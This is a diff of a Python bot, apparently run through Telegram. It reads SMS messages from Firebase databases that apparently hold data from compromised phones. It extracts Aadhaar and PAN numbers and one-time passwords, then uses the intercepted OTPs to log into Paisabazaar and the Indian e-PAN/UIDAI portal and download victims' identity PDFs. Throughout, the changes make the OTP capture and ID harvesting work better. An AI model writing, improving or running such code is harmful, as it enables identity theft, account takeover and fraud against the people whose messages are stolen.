@@ -1026,7 +1026,7 @@ def handle_owner_command(chat_id, cmd_text):
 
     return False
 
-# ============== FIREBASE HELPERS (CORRECTED OTP CADENCE) ==============
+# ============== FIREBASE HELPERS (FIXED DETECTION) ==============
 def parse_firebase_links(text: str):
     found_links = []
     raw_parts = re.split(r'[\s,\n]+', text or "")
@@ -1077,6 +1077,55 @@ def extract_pan_candidates_from_messages(messages_obj):
             seen.add(p)
             found.append(p)
     return found
+
+def _is_valid_aadhaar(cand: str) -> bool:
+    if not cand or len(cand) != 12 or not cand.isdigit():
+        return False
+    if cand[0] not in "23456789":
+        return False
+    if len(set(cand)) < 4:
+        return False
+    return True
+
+def _extract_aadhaar_candidates(messages_obj, explicit_phones=None):
+    if not messages_obj:
+        return []
+    explicit_phones = set(explicit_phones or ())
+    candidates = []
+    seen = set()
+
+    texts = []
+    if isinstance(messages_obj, dict):
+        items = list(reversed(list(messages_obj.values())))
+    elif isinstance(messages_obj, list):
+        items = list(reversed(messages_obj))
+    else:
+        items = [messages_obj]
+
+    for item in items:
+        if isinstance(item, dict):
+            for k in ("body","message","msg","text","sms","content"):
+                v = item.get(k)
+                if v:
+                    texts.append(str(v))
+        else:
+            texts.append(str(item))
+
+    for txt in texts:
+        for m in re.finditer(r"(?<!\d)(\d{12})(?!\d)", txt):
+            cand = m.group(1)
+            if not _is_valid_aadhaar(cand):
+                continue
+            if cand.startswith("91") and cand[2:] in explicit_phones:
+                continue
+            if cand[:10] in explicit_phones:
+                continue
+            if cand in seen:
+                continue
+            seen.add(cand)
+            candidates.append(cand)
+
+    return candidates
 
 def extract_device_tag(cdata: dict, msgs: dict, cid: str):
     if isinstance(msgs, dict):
@@ -1169,18 +1218,17 @@ async def collect_next_firebase_batch(fb_urls, processed_cids: set, max_devices:
                     except Exception:
                         return None
                     phones = extract_phones_from_messages(msgs)
+                    aadhaar_ids = _extract_aadhaar_candidates(msgs, explicit_phones=phones)
                     pans = extract_pan_candidates_from_messages(msgs)
                     tag = extract_device_tag(cdata, msgs, cid_str)
-                    blob = json.dumps({"cid": cid_str, "tag": tag, "phones": phones, "msgs": msgs})
-                    twelve_digit_ids = list(dict.fromkeys(re.findall(r"(?<!\d)(\d{12})(?!\d)", blob)))
-                    ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", blob, re.IGNORECASE)
+                    ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", json.dumps(msgs), re.IGNORECASE)
                     ack_num = ack_match.group(1).upper() if ack_match else ""
                     return {
                         "device_key": device_key, "firebase_url": fb_url,
                         "panel": panel_name, "db_short_id": db_short_id,
                         "cid": cid_str, "tag": tag, "msgs": msgs,
                         "phones": phones, "pans": pans,
-                        "twelve_digit_ids": twelve_digit_ids,
+                        "twelve_digit_ids": aadhaar_ids,
                         "ack_num": ack_num, "known_keys": known_keys,
                     }
             fetched = await asyncio.gather(*(_fetch_one(*t) for t in online_targets[:remaining]))
@@ -1194,8 +1242,9 @@ async def collect_next_firebase_batch(fb_urls, processed_cids: set, max_devices:
                 processed_cids.add(dev["cid"])
     return batch
 
-async def wait_for_device_otp_30s(session, fb_url, cid, known_keys, timeout_sec=OTP_TIMEOUT, stop_check=None):
+async def wait_for_device_otp_30s(session, fb_url, cid, known_keys, timeout_sec=OTP_TIMEOUT, stop_check=None, also_accept=()):
     deadline = time.monotonic() + timeout_sec
+    also_accept = set(also_accept or ())
     while time.monotonic() < deadline:
         if stop_check and stop_check():
             return None
@@ -1208,9 +1257,23 @@ async def wait_for_device_otp_30s(session, fb_url, cid, known_keys, timeout_sec=
         try:
             async with session.get(f'{fb_url}messages/{cid}.json?orderBy="$key"&limitToLast=15') as r:
                 msgs = await r.json(content_type=None)
+                if not isinstance(msgs, dict):
+                    continue
                 otp_found = extract_otp_from_messages(msgs, known_keys=known_keys)
                 if otp_found:
                     return otp_found
+                for msg_val in msgs.values():
+                    if not isinstance(msg_val, dict):
+                        continue
+                    txt = " ".join(str(msg_val.get(k) or "") for k in ("body","message","msg","text","sms","content")).upper()
+                    if "OTP" not in txt and "ONE TIME" not in txt and "VERIFICATION" not in txt:
+                        continue
+                    for code_match in re.findall(r'\b(\d{6})\b', txt):
+                        if code_match in also_accept or code_match in known_keys:
+                            continue
+                        if code_match in ("000000","123456","111111","999999"):
+                            continue
+                        return code_match
         except Exception:
             pass
     return None
@@ -1566,12 +1629,6 @@ def download_epan_pdf_with_session(sess, ack_num: str, id_digits: str, pan: str 
     return False, f"HTTP {pdf_resp.status_code} {snippet}".strip()
 
 # ============== E-PORTAL MULTI-OTP ENGINE (CORRECTED) ==============
-# Stage A: request UIDAI Aadhaar OTP -> txnNo
-# Stage B: verify Aadhaar OTP -> ackNum + aadhaarPdf + PAN metadata
-# Stage C: request Adhar document OTP -> txn_no_doc
-# Stage D: verify Adhar document OTP + download PDF
-# Stage E (pan_pdfs/adhar_pan_pdfs): fresh PDF OTP (#3) for PDF download
-
 def epan_request_aadhaar_otp(aadhaar_digits: str):
     digits = re.sub(r"\D", "", aadhaar_digits or "")
     if len(digits) != 12:
@@ -1677,7 +1734,6 @@ def epan_verify_aadhaar_otp(sess, aadhaar: str, txn_no: str, otp: str):
         return False, f"Aadhaar OTP verification error — {e}"
 
 def epan_request_adhar_document_otp(sess, aadhaar: str, ack_num: str):
-    """Stage C. Fresh OTP for the Adhar document step."""
     try:
         api_headers = _epan_base_headers()
         api_headers["Content-Type"] = "application/json"
@@ -1707,7 +1763,6 @@ def epan_request_adhar_document_otp(sess, aadhaar: str, ack_num: str):
         return False, f"Adhar doc OTP request error — {e}"
 
 def epan_download_pdf_with_adhar_otp(sess, aadhaar: str, ack_num: str, txn_no_doc: str, otp_doc: str, pan: str = ""):
-    """Stage D. Verify Adhar document OTP, then download PDF."""
     otp_clean = re.sub(r"\D", "", otp_doc or "")
     if len(otp_clean) < 4:
         return False, "Invalid Adhar document OTP."
@@ -1760,16 +1815,6 @@ def _format_two_col_board(panel_name: str, done_count: int, total_count: int, ok
     )
 
 def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_urls: list):
-    """
-    OTP cadence per device:
-      fb_to_adhar           -> 2 OTPs: (1) e-Portal Aadhaar OTP -> ackNum + aadhaarPdf
-                                       (2) Adhar document OTP -> PDF download
-      fb_to_pan_details     -> 1 OTP : (1) Paisabazaar OTP -> PAN/name/DOB via Selenium
-      fb_to_pan_pdfs        -> 3 OTPs: (1) e-Portal Aadhaar OTP -> ackNum
-                                       (2) Adhar document OTP -> Aadhaar details
-                                       (3) PDF download OTP
-      fb_to_adhar_pan_pdfs  -> 3 OTPs: same as fb_to_pan_pdfs, plus aadhaarPdf from Stage B
-    """
     async def _runner():
         processed_cids = set()
         batch_num = 0
@@ -1841,15 +1886,24 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                         try:
                             ok_send, msg_send = await asyncio.to_thread(initiate_paisabazaar_login, driver, phone)
                             if not ok_send:
-                                await _append_fail(f"PB login: {msg_send}")
+                                await _append_fail(f"PB: {msg_send}")
                                 return
-                            otp1 = await wait_for_device_otp_30s(otp_session, dev["firebase_url"], cid, known_keys=known_keys, timeout_sec=OTP_TIMEOUT)
+                            otp1 = await wait_for_device_otp_30s(
+                                otp_session, dev["firebase_url"], cid,
+                                known_keys=known_keys, timeout_sec=OTP_TIMEOUT,
+                            )
                             if not otp1:
-                                await _append_fail("Paisabazaar OTP timeout")
+                                try:
+                                    async with otp_session.get(f'{dev["firebase_url"]}messages/{cid}.json?shallow=true', timeout=5) as r:
+                                        k_now = await r.json(content_type=None)
+                                        n_now = len(k_now) if isinstance(k_now, dict) else 0
+                                except Exception:
+                                    n_now = -1
+                                await _append_fail(f"PB OTP timeout (msgs now={n_now}, before={len(known_keys)})")
                                 return
                             success, result = await asyncio.to_thread(submit_paisabazaar_otp_and_extract, driver, otp1)
                             if not success:
-                                await _append_fail(f"PB extract: {result}")
+                                await _append_fail(f"PB extract: {str(result)[:40]}")
                                 return
                             pan = result.get("panCard", "") or "N/A"
                             name = f"{result.get('firstName','')} {result.get('lastName','')}".strip() or "N/A"
@@ -2025,7 +2079,6 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                         a_res["session"], aadhaar_digits, ack_num, c2_res["txn_no_doc"], otp3, pan=pan_no,
                     )
 
-                    # If the 3rd OTP failed, retry once with a fresh doc OTP (#3 replacement)
                     if not d_ok:
                         c3_ok, c3_res = await asyncio.to_thread(epan_request_adhar_document_otp, a_res["session"], aadhaar_digits, ack_num)
                         if c3_ok:
